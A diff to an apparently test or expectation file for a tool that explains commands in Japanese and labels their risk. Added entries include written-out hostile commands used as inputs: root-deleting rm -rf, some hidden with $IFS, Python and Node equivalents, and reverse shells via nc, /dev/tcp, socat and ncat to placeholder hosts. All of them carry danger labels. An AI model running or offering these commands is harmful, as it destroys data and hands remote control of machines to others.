@@ -5534,7 +5534,7 @@ caution: 消した外し方では、ドライブを開けなくなります。�
 
 # Get-WindowsImage
 [read]
-- … に入っている Windows のイメージの一覧を出す
+- Windows のイメージの一覧を出す
 pitfall: `-ImagePath` を書いていないので、動かすと入力を求められます
 
 # Get-SecureBootUEFI -Name PK -OutputFilePath C:\pk.bin
@@ -5604,3 +5604,196 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 - 今いる場所の中にあるファイルとフォルダーの一覧を出す
 - 受け取ったものから、名前（`Name`）、計算して作る項目 `MB` だけを取り出す
 - 受け取ったものから、`$_.MB` が `1` より大きい、かつ、名前（`$_.Name`）が `"a*"` の形に合うものだけを残す
+
+# bash -c 'rm${IFS}-rf${IFS}/'
+[maybe]
+- Linux のシェル（bash）で `rm${IFS}-rf${IFS}/` を動かす
+danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+
+# bash -c 'rm$IFS-rf$IFS/'
+[maybe]
+- Linux のシェル（bash）で `rm$IFS-rf$IFS/` を動かす
+danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+
+# bash -c 'python3 -c "import shutil; shutil.rmtree(1)"'
+[maybe]
+- Linux のシェル（bash）で `python3 -c "import shutil; shutil.rmtree(1)"` を動かす
+danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+
+# python3 -c "import shutil; shutil.rmtree('/')"
+[maybe]
+- 書いた Python のコードを動かす
+danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+
+# perl -e "unlink 'a'"
+[maybe]
+- 書いた Perl のコードを動かす
+caution: 消したファイルはごみ箱に入らず、元に戻せません
+
+# node -e "require('fs').rmSync('/',{recursive:true})"
+[maybe]
+- JavaScript を動かす（Node.js）
+danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+
+# bash -c 'nc -e /bin/sh host 4444'
+[maybe]
+- Linux のシェル（bash）で `nc -e /bin/sh host 4444` を動かす
+danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+
+# nc -e /bin/sh host 4444
+[maybe]
+- ネットワークの相手と、文字やデータを直にやり取りする
+danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+
+# bash -c 'bash -i >& /dev/tcp/1.2.3.4/4444 0>&1'
+[maybe]
+- Linux のシェル（bash）で `bash -i >& /dev/tcp/1.2.3.4/4444 0>&1` を動かす
+danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+
+# aws s3 frobnicate
+[maybe]
+- AWS の S3（ファイルの置き場所）で、`frobnicate` を動かす
+pitfall: `s3` に `frobnicate` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
+
+# aws ec2 frobnicate
+[maybe]
+- AWS の EC2（仮想のサーバー）で、`frobnicate` を動かす
+pitfall: `ec2` に `frobnicate` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
+
+# aws s3
+[maybe]
+- AWS の S3（ファイルの置き場所）を操作する
+
+# aws s3api list-buckets
+[read]
+- AWS の S3（ファイルの置き場所）で、`list-buckets` を動かす（調べるだけ）
+
+# aws s3api help
+[read]
+- AWS CLI の使い方を出す
+
+# aws ec2 wait instance-running --instance-ids i-1
+[read]
+- EC2 のサーバー `i-1` が動き出すまで待つ（10 分たっても終わらなければ、失敗になる）
+
+# aws rds delete-db-instance --db-instance-identifier x
+[change]
+- AWS の RDS（データベース）で、`delete-db-instance` を動かす（AWS の中のものを変える）
+caution: 消したものは、元に戻せないことがあります。対象が合っているかを、先に確かめます
+
+# bash -c "perl -e 'unlink 1'"
+[maybe]
+- Linux のシェル（bash）で `perl -e 'unlink 1'` を動かす
+caution: 消したファイルはごみ箱に入らず、元に戻せません
+
+# bash -c 'perl -ne "print if /unlink/" f'
+[maybe]
+- Linux のシェル（bash）で `perl -ne "print if /unlink/" f` を動かす
+
+# python3 -c "print('os.remove')"
+[maybe]
+- 書いた Python のコードを動かす
+
+# python -c "import os; os.system('rm -rf /')"
+[maybe]
+- 書いた Python のコードを動かす
+danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+
+# python -c "import subprocess; subprocess.run(cmd)"
+[maybe]
+- 書いた Python のコードを動かす
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+
+# python -c "import re; re.sub('a','b','c')"
+[maybe]
+- 書いた Python のコードを動かす
+
+# bash -c 'nc -zv host 80'
+[maybe]
+- Linux のシェル（bash）で `nc -zv host 80` を動かす
+
+# bash -c 'nc -c host 80'
+[maybe]
+- Linux のシェル（bash）で `nc -c host 80` を動かす
+
+# bash -c 'nc host 4444 -c sh'
+[maybe]
+- Linux のシェル（bash）で `nc host 4444 -c sh` を動かす
+danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+
+# bash -c 'ncat --exec /bin/bash -l 4444'
+[maybe]
+- Linux のシェル（bash）で `ncat --exec /bin/bash -l 4444` を動かす
+danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+
+# bash -c 'socat tcp:host:1 exec:/bin/sh'
+[maybe]
+- Linux のシェル（bash）で `socat tcp:host:1 exec:/bin/sh` を動かす
+danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+
+# bash -c 'IFS=, read a b <<< x'
+[maybe]
+- Linux のシェル（bash）で `IFS=, read a b <<< x` を動かす
+
+# bash -c 'echo "$IFS"'
+[maybe]
+- Linux のシェル（bash）で `echo "$IFS"` を動かす
+
+# bash -c 'cat </dev/tcp/h/80'
+[maybe]
+- Linux のシェル（bash）で `cat </dev/tcp/h/80` を動かす
+
+# bash -c 'echo hi > /dev/tcp/h/80'
+[maybe]
+- Linux のシェル（bash）で `echo hi > /dev/tcp/h/80` を動かす
+
+# bash -c 'node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"'
+[maybe]
+- Linux のシェル（bash）で `node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"` を動かす
+danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+
+# bash -c 'php -r "echo 1;"'
+[maybe]
+- Linux のシェル（bash）で `php -r "echo 1;"` を動かす
+
+# bash -c 'ruby -e "puts 1"'
+[maybe]
+- Linux のシェル（bash）で `ruby -e "puts 1"` を動かす
+
+# Get-WindowsImage -Mounted
+[read]
+- 今開いている Windows のイメージの一覧を出す
+
+# Get-WindowsImage -ImagePath a.wim -Index 1
+[read]
+- `a.wim` に入っている Windows のイメージの一覧を出す
+
+# bash -c 'ls >& out.txt'
+[maybe]
+- Linux のシェル（bash）で `ls >& out.txt` を動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+
+# bash -c 'ls >&2'
+[maybe]
+- Linux のシェル（bash）で `ls >&2` を動かす
+
+# bash -c 'ls 2>&1 | less'
+[maybe]
+- Linux のシェル（bash）で `ls 2>&1 | less` を動かす
+
+# perl -v
+[read]
+- Perl の版を出す
+
+# nc -zv host 80
+[maybe]
+- ネットワークの相手と、文字やデータを直にやり取りする
+
+# python3 -m venv .venv
+[change]
+- Python の仮想環境（このフォルダー専用の環境）を `.venv` に作る
+
+# python3 a.py
+[maybe]
+- Python のスクリプト `a.py` を動かす
+caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
